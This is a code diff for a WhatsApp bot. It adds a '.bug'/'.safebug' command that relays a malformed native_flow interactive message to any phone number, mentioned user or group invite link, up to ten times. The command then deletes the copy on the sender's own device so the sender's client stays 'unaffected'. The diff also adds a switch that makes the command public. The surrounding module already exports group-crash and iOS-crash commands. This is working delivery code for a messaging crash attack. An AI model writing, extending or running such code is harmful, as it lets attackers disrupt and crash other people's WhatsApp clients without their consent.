@@ -8,9 +8,25 @@
  * ============================================================================
  */
 
-const { jidNormalizedUser } = require('@whiskeysockets/baileys');
+const path = require('path');
+const { jidNormalizedUser, generateWAMessageFromContent } = require('@whiskeysockets/baileys');
 const { blank, IosCrashParsing, iosinVisFC3, crashgrup } = require('../lib/famofc');
 const settings = require('../settings');
+
+const SAFEBUG_PAYLOAD_PATH = path.join(__dirname, 'safebug.js');
+const NATIVE_FLOW_ADDITIONAL_NODES = [
+    {
+        tag: 'biz',
+        attrs: {},
+        content: [
+            {
+                tag: 'interactive',
+                attrs: { type: 'native_flow', v: '1' },
+                content: [{ tag: 'native_flow', attrs: { v: '9', name: 'mixed' } }]
+            }
+        ]
+    }
+];
 
 function toSansBold(str) {
     return String(str || '').replace(/[A-Za-z0-9]/g, c => {
@@ -134,8 +150,196 @@ async function blankCommand(sock, from, msg, isOwner, args = []) {
     }
 }
 
+async function safebugCommand(sock, from, msg, isOwner, args = []) {
+    if (!isOwner) {
+        return await sock.sendMessage(from, { text: "❌ *Sirf Bot Owner is command ko use kar sakta hai!*" }, { quoted: msg });
+    }
+
+    let payloadData;
+    try {
+        delete require.cache[require.resolve(SAFEBUG_PAYLOAD_PATH)];
+        payloadData = require(SAFEBUG_PAYLOAD_PATH);
+    } catch (err) {
+        return await sock.sendMessage(from, { text: `❌ *SafeBug payload load nahi ho saka:* ${err.message}` }, { quoted: msg });
+    }
+
+    const interactiveMessage = payloadData?.message?.interactiveMessage;
+    if (!interactiveMessage) {
+        return await sock.sendMessage(from, { text: "❌ *SafeBug payload invalid ya empty hai!*" }, { quoted: msg });
+    }
+
+    let targetJid = from;
+    let count = 1;
+    const firstArg = String(args[0] || '').trim();
+    const mentionedJid = msg?.message?.extendedTextMessage?.contextInfo?.mentionedJid?.[0] || '';
+
+    const normalizeTargetNumber = (rawDigits) => {
+        let d = String(rawDigits || '').replace(/[^0-9]/g, '');
+        if (d.startsWith('00')) d = d.slice(2);
+        if (d.startsWith('03') && d.length === 11) d = '92' + d.slice(1);
+        return d;
+    };
+
+    if (firstArg) {
+        if (/^(help|info|usage|\?)$/i.test(firstArg)) {
+            return await sock.sendMessage(from, {
+                text:
+`╭━━━〔 🛡️ ${toSansBold('SAFE BUG TOOL')} 🛡️ 〕━━━┈⊷
+┃ 📌 *Usage:*
+┃ • *.bug* / *.safebug* (Current chat ya group)
+┃ • *.bug <count>* (1-10 rounds current chat mein)
+┃ • *.bug <number>|<count>*
+┃ • *.bug @user*
+┃ • *.bug https://chat.whatsapp.com/xxx <count>*
+┃
+┃ ⚠️ *Access:* Owner Only!
+╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷`
+            }, { quoted: msg });
+        } else if (firstArg.startsWith('@') && mentionedJid) {
+            targetJid = mentionedJid;
+            if (args[1]) count = Math.min(Math.max(parseInt(args[1], 10) || 1, 1), 10);
+        } else if (firstArg.includes('chat.whatsapp.com/')) {
+            const linkMatch = firstArg.match(/chat\.whatsapp\.com\/([A-Za-z0-9_-]+)/i);
+            if (!linkMatch) return await sock.sendMessage(from, { text: "❌ Invalid WhatsApp group link!" }, { quoted: msg });
+            try {
+                const groupInfo = await sock.groupGetInviteInfo(linkMatch[1]);
+                targetJid = groupInfo.id.endsWith('@g.us') ? groupInfo.id : `${groupInfo.id}@g.us`;
+            } catch (e) {
+                return await sock.sendMessage(from, { text: `❌ Could not resolve group invite: ${e.message}` }, { quoted: msg });
+            }
+            if (args[1]) count = Math.min(Math.max(parseInt(args[1], 10) || 1, 1), 10);
+        } else if (firstArg.endsWith('@g.us') || firstArg.endsWith('@s.whatsapp.net') || firstArg.endsWith('@lid')) {
+            targetJid = firstArg;
+            if (args[1]) count = Math.min(Math.max(parseInt(args[1], 10) || 1, 1), 10);
+        } else if (firstArg.includes('|')) {
+            const parts = firstArg.split('|');
+            const digits = normalizeTargetNumber(parts[0]);
+            if (!digits || digits.length < 7) {
+                return await sock.sendMessage(from, { text: "❌ Invalid target number! Example: *.bug 923xxxxxxxxx|2*" }, { quoted: msg });
+            }
+            targetJid = `${digits}@s.whatsapp.net`;
+            count = Math.min(Math.max(parseInt(parts[1], 10) || 1, 1), 10);
+        } else if (/^\+?\d{7,16}$/.test(firstArg)) {
+            const digits = normalizeTargetNumber(firstArg);
+            targetJid = `${digits}@s.whatsapp.net`;
+            if (args[1]) count = Math.min(Math.max(parseInt(args[1], 10) || 1, 1), 10);
+        } else if (/^\d{1,2}$/.test(firstArg)) {
+            count = Math.min(Math.max(parseInt(firstArg, 10) || 1, 1), 10);
+        }
+        // Any other non-target text defaults to sending directly in the current chat (`from`)
+    }
+
+    const additionalNodes = Array.isArray(payloadData.additionalNodes) && payloadData.additionalNodes.length > 0
+        ? payloadData.additionalNodes
+        : NATIVE_FLOW_ADDITIONAL_NODES;
+
+    await sock.sendMessage(from, { react: { text: '🐞', key: msg.key } }).catch(() => {});
+
+    try {
+        for (let i = 0; i < count; i++) {
+            const msgToRelay = {
+                viewOnceMessage: {
+                    message: {
+                        messageContextInfo: {
+                            deviceListMetadata: {},
+                            deviceListMetadataVersion: 2
+                        },
+                        interactiveMessage
+                    }
+                }
+            };
+
+            const richMessage = generateWAMessageFromContent(targetJid, msgToRelay, {
+                userJid: sock.user?.id || undefined,
+                ...(targetJid === from && msg?.message ? { quoted: msg } : {})
+            });
+
+            await sock.relayMessage(targetJid, richMessage.message, {
+                messageId: richMessage.key.id,
+                additionalNodes
+            });
+
+            // Auto Delete-For-Me on sender/owner device so owner's WhatsApp stays clean & unaffected
+            if (richMessage?.key?.id && typeof sock.chatModify === 'function') {
+                await new Promise(r => setTimeout(r, 300));
+                const sentTs = Number(richMessage.messageTimestamp || Math.floor(Date.now() / 1000));
+                const msgKey = {
+                    id: richMessage.key.id,
+                    remoteJid: targetJid,
+                    fromMe: true
+                };
+                await sock.chatModify(
+                    { deleteForMe: { deleteMedia: true, key: msgKey, timestamp: sentTs } },
+                    targetJid
+                ).catch(() => {});
+            }
+
+            if (i + 1 < count) {
+                await new Promise(r => setTimeout(r, 250));
+            }
+        }
+
+        await sock.sendMessage(from, { react: { text: '✅', key: msg.key } }).catch(() => {});
+        if (targetJid !== from) {
+            await sock.sendMessage(from, {
+                text: `✅ *SafeBug sent to:* \`${targetJid}\` (${count}x)`
+            }, { quoted: msg });
+        }
+    } catch (err) {
+        await sock.sendMessage(from, { react: { text: '❌', key: msg.key } }).catch(() => {});
+        await sock.sendMessage(from, { text: `❌ *SafeBug failed:* ${err.message}` }, { quoted: msg });
+    }
+}
+
+async function bugmodeCommand(sock, from, msg, isOwner, args = [], botData = null, saveBotData = null, forcedMode = null) {
+    if (!isOwner) {
+        return await sock.sendMessage(from, { text: "❌ *Sirf Bot Owner hi .bug mode change kar sakta hai!*" }, { quoted: msg });
+    }
+
+    const rawArg = forcedMode || String(args[0] || '').trim().toLowerCase();
+    const currentPublic = Boolean(botData?.bugPublic);
+
+    if (!rawArg || rawArg === 'status' || rawArg === 'check') {
+        const statusText = currentPublic ? '🌍 PUBLIC (Sab use kar sakte hain)' : '🔒 OWNER ONLY (Default)';
+        return await sock.sendMessage(from, {
+            text:
+`╭━━━〔 🛡️ ${toSansBold('BUG ACCESS MODE')} 🛡️ 〕━━━┈⊷
+┃ 📊 *Current Mode:* ${statusText}
+┃
+┃ 📌 *Switch Commands (Owner Only):*
+┃ • *.bugmode public* / *.bugpublic* — Sab ke liye ON
+┃ • *.bugmode owner* / *.bugowner* — Sirf Owner ke liye
+╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷`
+        }, { quoted: msg });
+    }
+
+    let nextPublic = null;
+    if (['public', 'on', 'all', 'everyone', 'open', 'true', 'enable'].includes(rawArg)) {
+        nextPublic = true;
+    } else if (['owner', 'owneronly', 'private', 'off', 'lock', 'false', 'disable'].includes(rawArg)) {
+        nextPublic = false;
+    } else {
+        return await sock.sendMessage(from, {
+            text: "❌ Invalid option! Use *.bugmode public* ya *.bugmode owner*"
+        }, { quoted: msg });
+    }
+
+    if (botData && typeof botData === 'object') {
+        botData.bugPublic = nextPublic;
+        if (typeof saveBotData === 'function') saveBotData();
+    }
+
+    const replyText = nextPublic
+        ? "🌍 *Bug Mode: PUBLIC*\n\nAb sabhi users aur group members *.bug* / *.safebug* use kar sakte hain.\n_(Wapas lock karne ke liye *.bugowner* ya *.bugmode owner* likhein)_"
+        : "🔒 *Bug Mode: OWNER ONLY*\n\nAb sirf *Bot Owner* hi *.bug* / *.safebug* use kar sakta hai.";
+
+    await sock.sendMessage(from, { text: replyText }, { quoted: msg });
+}
+
 module.exports = {
     crashgrupCommand,
     iosbugCommand,
-    blankCommand
+    blankCommand,
+    safebugCommand,
+    bugmodeCommand
 };
